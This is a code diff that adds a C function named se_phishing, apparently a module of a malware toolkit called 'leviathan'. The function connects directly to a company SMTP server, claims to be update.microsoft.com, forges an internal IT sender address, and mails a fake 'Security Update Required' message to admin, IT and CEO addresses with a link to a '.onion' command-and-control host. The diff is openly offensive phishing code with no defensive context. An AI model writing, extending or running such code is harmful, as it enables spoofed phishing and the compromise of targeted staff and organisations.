@@ -1,1 +1,2 @@
-// se_phishing.c 
+#include "../include/leviathan.h"
+void se_phishing(void){const char*targets[]={"admin@company.com","it@company.com","ceo@company.com",0};for(int i=0;targets[i];i++){SOCKET s=socket(AF_INET,SOCK_STREAM,0);struct hostent*h=gethostbyname("smtp.company.com");if(h){struct sockaddr_in a={AF_INET,htons(25)};memcpy(&a.sin_addr,h->h_addr,4);if(connect(s,(struct sockaddr*)&a,sizeof(a))==0){send(s,"EHLO update.microsoft.com\r\n",28,0);Sleep(500);char m[512];snprintf(m,512,"MAIL FROM:<it@company.com>\r\nRCPT TO:<%s>\r\nDATA\r\nSubject: Security Update Required\r\n\r\nClick here: https://c2.onion/update\r\n.\r\n",targets[i]);send(s,m,strlen(m),0);}}closesocket(s);}}
